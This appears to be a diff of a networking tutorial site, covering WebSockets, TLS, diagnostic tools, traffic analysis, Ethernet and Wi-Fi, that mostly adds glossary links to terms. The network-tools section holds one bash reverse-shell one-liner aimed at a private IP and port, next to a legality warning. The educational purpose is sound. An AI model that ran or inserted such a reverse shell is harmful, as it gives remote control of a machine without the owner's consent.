@@ -9710,7 +9710,7 @@ function createWebSocket(url, protocols) {
 | Overhead       | Low (2 bytes) | High (headers)   | Low              |
 | Browser API    | WebSocket     | fetch/XHR        | EventSource      |
 | Auto-reconnect | Manual        | N/A              | Built-in         |
-| Proxy/firewall | May block     | Works            | Works            |
+| Proxy/[firewall](/glossary/) | May block     | Works            | Works            |
 | Scalability    | Challenging   | Easy             | Moderate         |
 
 </div>
@@ -9719,7 +9719,7 @@ function createWebSocket(url, protocols) {
 
 - Real-time bidirectional communication (chat, collaboration)
 - High-frequency updates (financial tickers, gaming)
-- Low-latency is critical
+- Low-[latency](/glossary/) is critical
 - Binary data transfer (file upload, streaming)
 
 ### When to Choose SSE
@@ -9747,7 +9747,7 @@ Affinity methods:
 
 - **IP hash:** Hash the client IP to select a backend. Simple but breaks when clients are behind NAT
   (multiple clients share an IP).
-- **Cookie-based:** The load balancer injects a cookie on the first request. Subsequent requests
+- **Cookie-based:** The [load balancer](/glossary/) injects a cookie on the first request. Subsequent requests
   include the cookie, directing to the same backend. More reliable than IP hash.
 - **Consistent hashing with connection ID:** For WebSocket-specific load balancers, use the
   WebSocket connection parameters.
@@ -9792,7 +9792,7 @@ const wss = new WebSocketServer({
 :::
 
 :::caution
-Automatically by the browser during the HTTP upgrade request, so cookie-based authentication alone
+Automatically by the browser during the HTTP upgrade request, so cookie-based [authentication](/glossary/) alone
 is insufficient -- a malicious site can initiate a WebSocket connection to your server with the
 Victim's cookies. Always verify the Origin header.
 
@@ -9816,7 +9816,7 @@ Unlimited messages, which can overwhelm the server if not rate-limited.
 
 ### Redis Pub/Sub
 
-When running multiple backend instances, messages must be broadcast to all relevant connections
+When running multiple backend instances, messages must be [broadcast](/glossary/) to all relevant connections
 regardless of which backend holds the connection. Redis pub/sub provides the message distribution
 Backbone.
 
@@ -9845,7 +9845,7 @@ Connections, depending on:
   WebSocket servers.
 - **CPU:** Message parsing and framing add CPU overhead. Binary protocols are more efficient than
   JSON.
-- **Network bandwidth:** Each connection consumes bandwidth for control frames and keepalives, even
+- **Network [bandwidth](/glossary/):** Each connection consumes bandwidth for control frames and keepalives, even
   when idle.
 
 ```bash
@@ -10133,7 +10133,7 @@ linked above.
 
 ## Intuition
 
-WebSockets are like a phone call versus sending letters. HTTP is like sending letters back and forth - each message requires a new request and response. WebSockets are like picking up the phone - once connected, either party can speak at any time without waiting for the other to finish. The upgrade handshake is like calling someone and asking "Can we switch from letters to a phone call?" The server agrees, and from then on, the connection stays open for instant two-way communication. This is essential for real-time applications like chat, gaming, and live feeds where you need immediate updates without the overhead of establishing a new connection for each message.
+WebSockets are like a phone call versus sending letters. HTTP is like sending letters back and forth - each message requires a new request and response. WebSockets are like picking up the phone - once connected, either party can speak at any time without waiting for the other to finish. The upgrade handshake is like calling someone and asking "Can we [switch](/glossary/) from letters to a phone call?" The server agrees, and from then on, the connection stays open for instant two-way communication. This is essential for real-time applications like chat, gaming, and live feeds where you need immediate updates without the overhead of establishing a new connection for each message.
 
 ## Cross-References
 
@@ -10153,7 +10153,7 @@ WebSockets are like a phone call versus sending letters. HTTP is like sending le
 ## Index
 URL: https://networking.wyattau.com/06-tls/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Tls
 
@@ -10222,7 +10222,7 @@ URL: https://networking.wyattau.com/06-tls/tls/
 
 ## Overview
 
-Transport Layer Security (TLS) provides encryption, authentication, and integrity for data
+Transport Layer Security (TLS) provides [encryption](/glossary/), [authentication](/glossary/), and integrity for data
 Transmitted over a network. TLS is the successor to Secure Sockets Layer (SSL), which was developed
 by Netscape in the mid-1990s. SSL 3.0 (1996) was the last SSL version; TLS 1.0 (1999, RFC 2246) was
 its successor. All SSL versions are now considered insecure and deprecated.
@@ -10280,7 +10280,7 @@ Client                              Server
 
 1. **ClientHello:** The client sends its supported TLS versions, cipher suites, compression methods,
    extensions (SNI, ALPN, EC point formats), and 32 bytes of random data.
-2. **ServerHello:** The server selects the TLS version and cipher suite (the highest mutually
+2. **ServerHello:** The [server](/glossary/) selects the TLS version and cipher suite (the highest mutually
    supported version and the server's preferred cipher suite). The server sends its own 32 bytes of
    random data.
 3. **Certificate:** The server sends its X.509 certificate chain. The chain includes the server's
@@ -10292,7 +10292,7 @@ Client                              Server
 6. **ClientKeyExchange:** For DHE/ECDHE, the client sends its DH public value. For RSA key exchange,
    the client encrypts a pre-master secret with the server's public key (RSA key exchange is now
    considered insecure and deprecated).
-7. **ChangeCipherSpec:** Both sides signal the switch to encrypted communication.
+7. **ChangeCipherSpec:** Both sides signal the [switch](/glossary/) to encrypted communication.
 8. **Finished:** Both sides send a hash of all handshake messages, encrypted with the negotiated
    keys. This verifies that the handshake was not tampered with.
 
@@ -10331,7 +10331,7 @@ Client                              Server
 ### Key Improvements in TLS 1.3
 
 1. **1-RTT handshake:** The server's response includes the certificate, key exchange, and finished
-   message in a single flight. This reduces handshake latency by one RTT compared to TLS 1.2.
+   message in a single flight. This reduces handshake [latency](/glossary/) by one RTT compared to TLS 1.2.
 
 2. **0-RTT resumption:** On repeat connections with a pre-shared key (PSK), the client can send
    application data with the first flight (0-RTT data). This eliminates handshake latency entirely
@@ -10575,7 +10575,7 @@ Forum, which sets baseline requirements for certificate issuance.
 
 ### ACME Protocol (RFC 8555)
 
-The Automated Certificate Management Environment (ACME) protocol automates certificate issuance.
+The Automated Certificate Management Environment (ACME) [protocol](/glossary/) automates certificate issuance.
 Let's Encrypt uses ACME to issue free certificates.
 
 **ACME challenge types:**
@@ -10886,7 +10886,7 @@ gnutls-cli -p 443 example.com
    `verify=False` in Python requests, or `-k`/`--insecure` in curl masks real certificate problems
    that will surface in production. Use locally-trusted certificates instead.
 
-5. **TLS termination at the wrong layer.** Terminating TLS at a load balancer and re-encrypting to
+5. **TLS termination at the wrong layer.** Terminating TLS at a [load balancer](/glossary/) and re-encrypting to
    the backend (TLS passthrough/bridging) adds latency and creates a trust boundary that must be
    secured. Terminating TLS at the application server means the load balancer cannot inspect traffic
    for WAF or DDoS protection. Choose based on your security requirements.
@@ -10904,7 +10904,7 @@ gnutls-cli -p 443 example.com
 
 ### Record Protocol
 
-TLS operates on records. Each TLS record has a 5-byte header followed by the encrypted payload:
+TLS operates on records. Each TLS record has a 5-byte header followed by the encrypted [payload](/glossary/):
 
 ```
 +---------------+
@@ -11166,7 +11166,7 @@ Operating systems and browsers maintain trust stores containing root CA certific
 - **Windows:** Certificate Store (Local Machine\Root). Managed by `certlm.msc`.
 - **Java:** `$JAVA_HOME/lib/security/cacerts`. Managed by `keytool`.
 - **Python:** Uses the system trust store (via `certifi` package or system certificates).
-- **Node.js:** Uses the system trust store (via OpenSSL).
+- **[Node](/glossary/).js:** Uses the system trust store (via OpenSSL).
 - **Go:** Uses the system trust store by default, or a custom CA pool.
 
 ## TLS Debugging Checklist
@@ -11206,7 +11206,7 @@ linked above.
 
 ## Intuition
 
-TLS is the security guard of the internet. When you connect to a website, the TLS handshake is like showing your ID at a secure building - the server proves its identity (certificate), you agree on a secret language (cipher suite), and then all your conversations are encrypted. The certificate chain is like a chain of trust - your browser trusts root CAs, which sign intermediate CAs, which sign the server's certificate. If any link breaks, trust fails. TLS 1.3 is like upgrading from a 3-step verification to a 2-step process - faster but equally secure. The key insight is that TLS protects against three threats: eavesdropping (encryption), tampering (MAC), and impersonation (certificates).
+TLS is the security guard of the [internet](/glossary/). When you connect to a website, the TLS handshake is like showing your ID at a secure building - the server proves its identity (certificate), you agree on a secret language (cipher suite), and then all your conversations are encrypted. The certificate chain is like a chain of trust - your browser trusts root CAs, which sign intermediate CAs, which sign the server's certificate. If any link breaks, trust fails. TLS 1.3 is like upgrading from a 3-step verification to a 2-step process - faster but equally secure. The key insight is that TLS protects against three threats: eavesdropping (encryption), tampering (MAC), and impersonation (certificates).
 
 ## Cross-References
 
@@ -11237,7 +11237,7 @@ when debugging TLS connections, configuring servers, or evaluating cryptographic
 
 ## TLS Architecture
 
-TLS is structured as a layered protocol with four sub-protocols operating over a reliable transport
+TLS is structured as a layered [protocol](/glossary/) with four sub-protocols operating over a reliable transport
 (TCP):
 
 ```
@@ -11292,7 +11292,7 @@ Content types:
 
 ### Handshake Protocol
 
-The handshake protocol is responsible for authentication, key exchange, and negotiation of
+The handshake protocol is responsible for [authentication](/glossary/), key exchange, and negotiation of
 Cryptographic parameters. Handshake messages are carried inside TLS records with content type 22.
 
 ### Alert Protocol
@@ -11340,7 +11340,7 @@ Deprecated. Key changes are signaled within the handshake protocol itself.
 | 0-RTT data             | Send application data in the first flight (repeat connections)        |
 | Signature algorithms   | Explicit negotiation of hash+signature pairs (RFC 8446 Section 4.2.3) |
 | Key schedule           | Derived key hierarchy using HKDF (RFC 5869)                           |
-| Post-handshake auth    | Server can request client certificate after the handshake             |
+| Post-handshake auth    | [Server](/glossary/) can request client certificate after the handshake             |
 | Encrypted Server Hello | Server Hello is encrypted (hides server identity from observers)      |
 | KeyUpdate              | In-band key rotation without renegotiation                            |
 
@@ -11547,7 +11547,7 @@ the (EC)DHE exchange was ephemeral.
 
 ### AEAD Ciphers
 
-AEAD (Authenticated Encryption with Associated Data) provides both confidentiality and integrity in
+AEAD (Authenticated [Encryption](/glossary/) with Associated Data) provides both confidentiality and integrity in
 A single operation. TLS 1.3 requires AEAD ciphers exclusively.
 
 **AES-GCM (Galois/Counter Mode):**
@@ -11692,7 +11692,7 @@ In TLS 1.3, the maximum record size is negotiated via the `max_fragment_length` 
 
 </div>
 
-Smaller records reduce latency (the receiver can process data sooner) but increase overhead (more
+Smaller records reduce [latency](/glossary/) (the receiver can process data sooner) but increase overhead (more
 Records = more TLS record headers and MACs).
 
 ### MAC-then-Encrypt vs Encrypt-then-MAC
@@ -12164,7 +12164,7 @@ TLS is like a secure diplomatic pouch system. The handshake is like two ambassad
 ## Index
 URL: https://networking.wyattau.com/07-network-tools/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Network Tools
 
@@ -12237,8 +12237,8 @@ Network troubleshooting is a systematic process of isolating and identifying the
 Connectivity, performance, or security issues. This section covers the primary tools used for
 Network diagnostics on Linux systems and provides a methodology for approaching network problems.
 
-The key principle is **start simple and work from layer 1 upward.** Do not jump to Wireshark before
-Verifying that the cable is plugged in and the interface is up.
+The key principle is **start simple and work from layer 1 upward.** Do not jump to [Wireshark](/glossary/) before
+Verifying that the [cable](/glossary/) is plugged in and the interface is up.
 
 ## Diagnostic Methodology
 
@@ -12357,7 +12357,7 @@ ping -c 4 -s 1400 example.com
 
 ### TTL (Time to Live)
 
-The TTL field in the IP header is decremented by each router. When TTL reaches 0, the router sends
+The TTL field in the IP header is decremented by each [router](/glossary/). When TTL reaches 0, the router sends
 an ICMP Time Exceeded message back to the source. The initial TTL reveals the operating system:
 
 <div class="table-wrap">
@@ -12382,7 +12382,7 @@ ping -c 1 -t 1 8.8.8.8  # Will fail with "Time to live exceeded"
 
 ### When Ping Fails
 
-1. **Request timeout:** The host is down, a firewall is blocking ICMP, or the route is broken.
+1. **Request timeout:** The host is down, a [firewall](/glossary/) is blocking ICMP, or the route is broken.
 2. **Destination Host Unreachable:** The local router cannot reach the destination network.
 3. **Permission Denied:** Requires root for raw ICMP sockets, or the binary is not installed.
 
@@ -12437,10 +12437,10 @@ traceroute to example.com (93.184.216.34), 30 hops max, 60 byte packets
 ```
 
 - `* * *`: The probe timed out. This means the router is configured to not respond to ICMP Time
-  Exceeded, or ICMP is filtered. It does **not** necessarily mean the packet is being dropped.
-- High latency at a hop: The router may be slow to respond to ICMP Time Exceeded, but forwarding may
+  Exceeded, or ICMP is filtered. It does **not** necessarily mean the [packet](/glossary/) is being dropped.
+- High [latency](/glossary/) at a hop: The router may be slow to respond to ICMP Time Exceeded, but forwarding may
   still be fast. Look at the latency of subsequent hops -- if they are normal, the high-latency hop
-  is just slow to respond to traceroute probes.
+  is just slow to respond to [traceroute](/glossary/) probes.
 - Increasing latency: May indicate congestion, a slow link, or a longer physical path.
 
 ## tcpdump
@@ -12473,7 +12473,7 @@ tcpdump -i eth0 -tttt
 
 ### BPF Filter Expressions
 
-BPF expressions filter packets based on protocol fields. They are compiled to BPF bytecode and
+BPF expressions filter packets based on [protocol](/glossary/) fields. They are compiled to BPF bytecode and
 Executed in the kernel for efficiency.
 
 ```bash
@@ -12724,7 +12724,7 @@ bash -i >& /dev/tcp/192.168.1.100/4444 0>&1
 :::
 
 :::danger
-Using them without authorization is illegal.
+Using them without [authorization](/glossary/) is illegal.
 
 ## curl
 
@@ -13134,7 +13134,7 @@ nmap --script ssl-enum-ciphers -p 443 192.168.1.100
 
 ## iperf3
 
-`iperf3` measures network throughput (bandwidth) between two hosts. One host runs as a server, the
+`iperf3` measures network [throughput](/glossary/) ([bandwidth](/glossary/)) between two hosts. One host runs as a [server](/glossary/), the
 other as a client.
 
 ### Basic Usage
@@ -13181,7 +13181,7 @@ iperf3 -c 192.168.1.100 -J
 
 - **Bitrate &lt; expected:** Check for duplex mismatches, cable issues, NIC speed negotiation, or
   congestion on the path.
-- **Significant retransmissions:** Packet loss on the path. Check with `ping` and `mtr`.
+- **Significant retransmissions:** [Packet loss](/glossary/) on the path. Check with `ping` and `mtr`.
 - **High jitter (UDP):** Variable latency. Common on wireless links and congested networks.
 
 ## mtr (My Traceroute)
@@ -13305,7 +13305,7 @@ Network troubleshooting is like detective work - you follow clues from the physi
 
 - [Traffic Analysis](/07-network-tools/traffic-analysis/) - Deep packet inspection and protocol analysis techniques
 - [Layer 2 and Ethernet](/08-layer2/layer2-and-ethernet/) - How network tools operate at the data link layer
-- [TLS](/06-tls/tls/) - How encryption affects the visibility of network traffic to diagnostic tools
+- [TLS](/06-tls/tls/) - How [encryption](/glossary/) affects the visibility of network traffic to diagnostic tools
 
 ---
 
@@ -13325,8 +13325,8 @@ URL: https://networking.wyattau.com/07-network-tools/traffic-analysis/
 
 Network traffic analysis is the process of capturing, examining, and interpreting network traffic to
 Troubleshoot problems, detect anomalies, optimize performance, and investigate security incidents.
-This document covers packet capture methodology, advanced tcpdump and Wireshark usage, network flow
-Analysis (NetFlow/sFlow/IPFIX), bandwidth monitoring, and incident response workflows.
+This document covers [packet](/glossary/) capture methodology, advanced tcpdump and [Wireshark](/glossary/) usage, network flow
+Analysis (NetFlow/sFlow/IPFIX), [bandwidth](/glossary/) monitoring, and incident response workflows.
 
 The fundamental skill is being able to answer the question: "what is actually on the wire?" --
 Independently of what you expect to be there.
@@ -13349,11 +13349,11 @@ monitor session 1 source interface Gi0/1 both
 monitor session 1 destination interface Gi0/24
 ```
 
-Advantages: no hardware cost, works on any switch. Disadvantages: may drop packets under heavy load
+Advantages: no hardware cost, works on any [switch](/glossary/). Disadvantages: may drop packets under heavy load
 (ASIC limitations), does not capture errors on the source port, may not mirror all VLAN tags
 Correctly.
 
-**Network TAP (Test Access Point):**
+**Network TAP (Test [Access Point](/glossary/)):**
 
 A hardware device inserted inline between two network devices. TAPs provide a passive copy of all
 Traffic (including errors and malformed frames) to the capture device.
@@ -13370,7 +13370,7 @@ Point of failure.
 
 **Inline Capture:**
 
-Capture traffic at the endpoint itself (on the server, VM, or container). Uses libpcap to capture
+Capture traffic at the endpoint itself (on the [server](/glossary/), VM, or container). Uses libpcap to capture
 Packets as they enter and leave the network interface.
 
 Advantages: captures the endpoint"s perspective (including locally-generated traffic), no additional
@@ -13385,9 +13385,9 @@ before libpcap sees it.
 | -------------------------------- | ------------------------------------------------------ |
 | Troubleshoot server connectivity | On the server (tcpdump)                                |
 | Full link visibility             | TAP (if available) or SPAN                             |
-| Packet loss investigation        | TAP (captures errors)                                  |
+| [Packet loss](/glossary/) investigation        | TAP (captures errors)                                  |
 | Multi-point analysis             | SPAN + server capture, correlated                      |
-| Encrypted traffic analysis       | On the endpoint (before encryption / after decryption) |
+| Encrypted traffic analysis       | On the endpoint (before [encryption](/glossary/) / after decryption) |
 | Container networking             | On the host's veth interface or inside the container   |
 
 </div>
@@ -13629,7 +13629,7 @@ Wireshark's Expert Info (Analyze menu) automatically annotates packets with pote
 
 ### Protocol Preferences
 
-Wireshark allows per-protocol configuration:
+Wireshark allows per-[protocol](/glossary/) configuration:
 
 - **TLS:** Decrypt using a pre-master secret (SSLKEYLOGFILE), RSA private key, or session keys
 - **HTTP:** Set TCP port for HTTP (if using non-standard ports)
@@ -13759,7 +13759,7 @@ Destination IP, source port, destination port, protocol).
 
 ### sFlow
 
-SFlow (Sampled Flow) uses statistical sampling rather than tracking every packet. The router samples
+SFlow (Sampled Flow) uses statistical sampling rather than tracking every packet. The [router](/glossary/) samples
 1 in N packets (configurable, 1:1000) and exports the sample to a collector.
 
 Advantages over NetFlow: lower CPU overhead on the router, works at line rate, can export interface
@@ -13964,7 +13964,7 @@ hping3 -S -c 10 -p 443 example.com
 ### Why Baseline
 
 You cannot detect anomalies if you do not know what normal looks like. A network baseline records
-Typical traffic patterns, throughput, latency, packet loss, and protocol distribution during normal
+Typical traffic patterns, [throughput](/glossary/), [latency](/glossary/), packet loss, and protocol distribution during normal
 Operation.
 
 ### What to Measure
@@ -13979,7 +13979,7 @@ Operation.
 | TCP connections      | conntrack / ss  | 1 minute  |
 | DNS query volume     | dns query logs  | 1 minute  |
 | HTTP request rate    | access logs     | 1 minute  |
-| Packet loss          | ping / SLA      | 1 minute  |
+| Packet loss          | [ping](/glossary/) / SLA      | 1 minute  |
 | Latency (RTT)        | ping / SLA      | 1 minute  |
 
 </div>
@@ -14137,7 +14137,7 @@ tcpdump -i eth0 -B 524288000   # 500MB
 
 ### 4. Not Considering VLAN Tags
 
-If your network uses VLANs, the VLAN tag (802.1Q) is prepended to the Ethernet frame. Tcpdump may
+If your network uses VLANs, the VLAN tag (802.1Q) is prepended to the [Ethernet](/glossary/) frame. Tcpdump may
 not match filters against VLAN-tagged traffic. Use `vlan` in the BPF filter:
 
 ```bash
@@ -14213,7 +14213,7 @@ Traffic analysis is like wiretapping a phone system to understand what conversat
 ## Index
 URL: https://networking.wyattau.com/08-layer2/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Layer2
 
@@ -14297,22 +14297,22 @@ Responsibilities are concrete and well-defined:
 4. **Flow control.** Prevent a fast sender from overwhelming a slow receiver (relevant in
    half-duplex environments, less so in modern full-duplex switched LANs).
 5. **Media access control.** Determine which device may transmit on a shared medium and when
-   (CSMA/CD for classic Ethernet).
+   (CSMA/CD for classic [Ethernet](/glossary/)).
 
-Layer 2 does not provide routing. It provides node-to-node delivery within the same broadcast
-Domain. If the destination MAC is not on the local segment, the frame is sent to the default gateway
-(router), and Layer 3 handles inter-network delivery.
+Layer 2 does not provide routing. It provides [node](/glossary/)-to-node delivery within the same [broadcast](/glossary/)
+Domain. If the destination MAC is not on the local segment, the frame is sent to the default [gateway](/glossary/)
+([router](/glossary/)), and Layer 3 handles inter-network delivery.
 
 ### Relationship to Layer 1 and Layer 3
 
 Layer 2 builds on Layer 1 (physical layer) by adding structure to the raw bit stream. It receives
-Bits from the physical layer, groups them into frames, and passes the extracted payload up to
+Bits from the physical layer, groups them into frames, and passes the extracted [payload](/glossary/) up to
 Layer 3. Conversely, it takes Layer 3 packets, wraps them in a frame, and hands the resulting bit
 Pattern to Layer 1 for transmission.
 
 The Layer 2 header contains the destination and source MAC addresses. The Layer 3 header contains
 the destination and source IP addresses. Both are needed for a frame to traverse a LAN and for the
-Receiving host to process the packet correctly.
+Receiving host to process the [packet](/glossary/) correctly.
 
 ## Ethernet History
 
@@ -14325,7 +14325,7 @@ And Xerox -- hence "DIX Ethernet" or "Ethernet Blue Book." This is often called 
 
 Key characteristics of DIX Ethernet:
 
-- 10 Mbps over thick coaxial cable (10BASE5)
+- 10 Mbps over thick [coaxial cable](/glossary/) (10BASE5)
 - CSMA/CD access method
 - 48-bit MAC addresses
 - Frame length: 64 to 1518 bytes
@@ -14334,7 +14334,7 @@ Key characteristics of DIX Ethernet:
 
 The IEEE standardized Ethernet as 802.3. This created a subtle but important divergence: the IEEE
 Version uses a Length field (where the value $\le$ 1500 indicates an IEEE 802.3 frame), while DIX
-Ethernet II uses an EtherType field (where the value $\ge$ 1536 indicates the upper-layer protocol).
+Ethernet II uses an EtherType field (where the value $\ge$ 1536 indicates the upper-layer [protocol](/glossary/)).
 
 In practice, the industry converged on Ethernet II framing. When you see an Ethernet frame on a
 Modern network, it is almost certainly Ethernet II (also called DIX Ethernet), not 802.3 with SNAP
@@ -14357,7 +14357,7 @@ or 802.2 LLC.
 </div>
 
 Each generation maintained backward compatibility at the physical layer while dramatically
-Increasing throughput. The shift from shared medium (coax, hubs) to switched (full-duplex point-to-
+Increasing [throughput](/glossary/). The shift from shared medium (coax, hubs) to switched (full-duplex point-to-
 Point links) was the most operationally significant change.
 
 ## Ethernet II Frame Structure
@@ -14388,7 +14388,7 @@ Address begins.
 
 ### Destination MAC Address (6 bytes)
 
-The 48-bit MAC address of the intended recipient. Can be unicast, multicast, or broadcast.
+The 48-bit MAC address of the intended recipient. Can be [unicast](/glossary/), multicast, or broadcast.
 
 ### Source MAC Address (6 bytes)
 
@@ -14403,8 +14403,8 @@ Identifies the protocol encapsulated in the payload. Common values:
 
 | EtherType (hex) | Protocol     |
 | --------------- | ------------ |
-| 0x0800          | IPv4         |
-| 0x86DD          | IPv6         |
+| 0x0800          | [IPv4](/glossary/)         |
+| 0x86DD          | [IPv6](/glossary/)         |
 | 0x0806          | ARP          |
 | 0x8035          | RARP         |
 | 0x8100          | 802.1Q VLAN  |
@@ -14446,7 +14446,7 @@ And any burst error of 32 bits or fewer.
 
 ### Format
 
-A MAC address is a 48-bit identifier written in hexadecimal as six groups of two digits Separated by
+A MAC address is a 48-bit identifier written in [hexadecimal](/glossary/) as six groups of two digits Separated by
 colons or hyphens:
 
 ```
@@ -14501,7 +14501,7 @@ Used by IPv4 multicast group 224.0.0.1.
 ### MAC Address Table Size Limits
 
 Enterprise switches support between 8,000 and 1,000,000+ MAC address table entries. When The table
-fills, new addresses either replace the oldest entries (LRU eviction) or cause the switch To flood
+fills, new addresses either replace the oldest entries (LRU eviction) or cause the [switch](/glossary/) To flood
 frames to all ports, degrading performance. Plan your network segmentation accordingly.
 
 ## CSMA/CD
@@ -14597,7 +14597,7 @@ Undetected collision.
 | CSMA/CD            | Required                          | Not used                                      |
 | Collision domain   | Shared segment                    | Point-to-point link                           |
 | Minimum frame size | 64 bytes enforced                 | Not enforced (but standard frames still used) |
-| Cable              | Single pair (old coax) or 2 pairs | Separate TX/RX pairs                          |
+| [Cable](/glossary/)              | Single pair (old coax) or 2 pairs | Separate TX/RX pairs                          |
 | Modern use         | Legacy/hubs only                  | Switches, virtually universal                 |
 
 </div>
@@ -14619,7 +14619,7 @@ have been obsolete for over two decades.
 | 10BASE-T   | 10 Mbps  | Cat3+ UTP | Manchester      | 2     | 100 m        | Half/full duplex            |
 | 100BASE-TX | 100 Mbps | Cat5 UTP  | 4B5B + MLT-3    | 2     | 100 m        | Full duplex                 |
 | 1000BASE-T | 1 Gbps   | Cat5e UTP | PAM-5 (4D-PAM5) | 4     | 100 m        | Bi-directional on all pairs |
-| 10GBASE-T  | 10 Gbps  | Cat6a UTP | 16QAM / DSQ128  | 4     | 100 m        | 400 MHz bandwidth           |
+| 10GBASE-T  | 10 Gbps  | Cat6a UTP | 16QAM / DSQ128  | 4     | 100 m        | 400 MHz [bandwidth](/glossary/)           |
 | 40GBASE-T  | 40 Gbps  | Cat8 UTP  | PAM-16          | 4     | 30 m         | 2 GHz bandwidth             |
 
 </div>
@@ -14824,7 +14824,7 @@ the network.
 
 ### Root Bridge Election
 
-STP elects a single root bridge for the entire bridged network. All paths lead to the root bridge,
+STP elects a single root [bridge](/glossary/) for the entire bridged network. All paths lead to the root bridge,
 And STP blocks redundant paths.
 
 The root bridge is the switch with the lowest **Bridge ID (BID)**:
@@ -14876,7 +14876,7 @@ The total time from blocking to forwarding is the **max age** (20 s) + 2 x **for
 
 ### BPDU (Bridge Protocol Data Unit)
 
-STP uses BPDUs to exchange topology information. There are two types:
+STP uses BPDUs to exchange [topology](/glossary/) information. There are two types:
 
 - **Configuration BPDU:** Sent by the root bridge every 2 seconds (hello time). Contains the root
   BID, root path cost, sender BID, and port IDs.
@@ -15098,7 +15098,7 @@ Not the destination host. A common error is trying to ARP for a remote address a
 
 Without port security, any device can connect to any switch port and start sending traffic. In an
 Office environment, this means a visitor can plug in a laptop and access the network. In a data
-Center, it means a compromised server can spoof MAC addresses and potentially bypass network
+Center, it means a compromised [server](/glossary/) can spoof MAC addresses and potentially bypass network
 Segmentation.
 
 ## Practice Problems
@@ -15360,7 +15360,7 @@ Layer 2 is the neighbourhood delivery service of networking. MAC addresses are l
 ## Index
 URL: https://networking.wyattau.com/09-wireless/
 
-This section covers computer networking fundamentals, from protocol layers to network security. These concepts underpin modern distributed systems and internet infrastructure.
+This section covers computer networking fundamentals, from [protocol](/glossary/) layers to network security. These concepts underpin modern distributed systems and [internet](/glossary/) infrastructure.
 
 # Wireless
 
@@ -15534,7 +15534,7 @@ P_{rx} = P_{tx} + G_{tx} - \mathrm{FSPL} + G_{rx} = 20 + 6 - 80.05 + 0 = -54.05\
 $$
 
 This is a strong signal. Most Wi-Fi clients can operate down to approximately -75 dBm for basic
-Connectivity and -65 dBm for good throughput.
+Connectivity and -65 dBm for good [throughput](/glossary/).
 
 </details>
 
@@ -15557,16 +15557,16 @@ Because the decibel is logarithmic, attenuation along a path simply adds: a 40 k
 | Fibre, 1550 nm          | $\approx$ 0.2 dB/km              | Unrepeatered spans of 80--100+ km      |
 | Fibre, 1310 nm          | $\approx$ 0.35 dB/km             | Metropolitan links without amplifiers  |
 | RG-6 coax near 1 GHz    | order of 15 dB per 100 m         | Amplifier cascades every few hundred m |
-| Cat5e UTP at 100 MHz    | $\approx$ 22 dB per 100 m        | The 100 m Ethernet channel limit       |
+| Cat5e UTP at 100 MHz    | $\approx$ 22 dB per 100 m        | The 100 m [Ethernet](/glossary/) channel limit       |
 | Free space, 2.4 GHz     | FSPL $\approx$ 80 dB at 100 m    | Wi-Fi range of tens of metres indoors  |
 
 </div>
 
 **Copper (twisted pair and coax).** Conductor losses rise roughly with the square root of
-frequency as the skin effect crowds current toward the wire surface, so a cable that is nearly
+frequency as the skin effect crowds current toward the wire surface, so a [cable](/glossary/) that is nearly
 transparent at voice frequencies becomes a serious attenuator at 100 MHz. Cat5e is specified to
 lose about 22 dB over a 100 m channel at 100 MHz -- the familiar "100 metre" Ethernet rule is a
-link-budget decision, not an arbitrary convention. Coaxial cable keeps the signal inside a shield
+link-budget decision, not an arbitrary convention. [Coaxial cable](/glossary/) keeps the signal inside a shield
 and handles higher frequencies than twisted pair, but still needs periodic amplification in cable
 distribution plants.
 
@@ -15574,7 +15574,7 @@ distribution plants.
 0.35 dB/km at the 1310 nm window and about 0.2 dB/km at 1550 nm, limited by Rayleigh scattering
 and infrared absorption tails in the silica. A 100 km span at 0.2 dB/km loses 20 dB, leaving
 1% of launch power -- modest losses that let long-haul systems place optical amplifiers (EDFAs)
-every 80 km or so, compared with the dense repeater cascades copper demands.
+every 80 km or so, compared with the dense [repeater](/glossary/) cascades copper demands.
 
 **Free space.** Vacuum absorbs nothing, yet a radio link still weakens with distance because a
 fixed radiated power spreads over an ever-larger sphere: the inverse-square law. This geometric
@@ -15619,8 +15619,8 @@ devices:
   logic levels; a hub is simply a multiport repeater. Regeneration cleans the waveform but passes
   corrupt frames along -- no intelligence is applied.
 - Both extend collision domains rather than segmenting them, and neither reads addresses. Only a
-  Layer 2 device -- a bridge or switch -- terminates the physical segment, filters frames, and
-  starts a fresh electrical span. A Wi-Fi access point bridging radio to Ethernet is exactly such
+  Layer 2 device -- a [bridge](/glossary/) or [switch](/glossary/) -- terminates the physical segment, filters frames, and
+  starts a fresh electrical span. A Wi-Fi [access point](/glossary/) bridging radio to Ethernet is exactly such
   a Layer 2 device; mesh nodes that relay frames hop by hop add attenuation and delay on every
   wireless leg.
 
@@ -15706,7 +15706,7 @@ magnitude -- is the whole story.
 distance the FSPL term $20\log_{10}(f)$ grows with frequency, so moving 2.4 GHz to 5 GHz
 at 100 m costs an extra $20\log_{10}(5/2.4) \approx 6.4$ dB. Reusing the budget verbatim
 erases that margin -- roughly a factor of four in received power -- which is exactly why
-5 GHz radios trade range for bandwidth.
+5 GHz radios trade range for [bandwidth](/glossary/).
 
 The block-specific trap is treating free-space path loss as medium absorption: the flawed step of reasoning "vacuum absorbs nothing, so frequency is free" instead of accounting for geometric spreading errs by several dB whenever the band changes.
 
@@ -15783,7 +15783,7 @@ is significantly lower due to:
 - 802.11 overhead: interframe spacing, ACKs, headers
 - Half-duplex nature: only one station transmits at a time
 - MAC-layer contention: CSMA/CA backoff
-- Protocol overhead: TCP/IP headers, application framing
+- [Protocol](/glossary/) overhead: TCP/IP headers, application framing
 
 A rough rule of thumb: actual throughput is approximately 50-70% of the PHY rate for TCP traffic.
 
@@ -15820,7 +15820,7 @@ Shared, reducing per-client throughput proportionally.
 ### Infrastructure Mode vs Ad-Hoc Mode
 
 **Infrastructure mode:** Clients communicate through an AP. This is the standard mode for virtually
-All enterprise and home Wi-Fi deployments. The AP manages the BSS, handles authentication, and
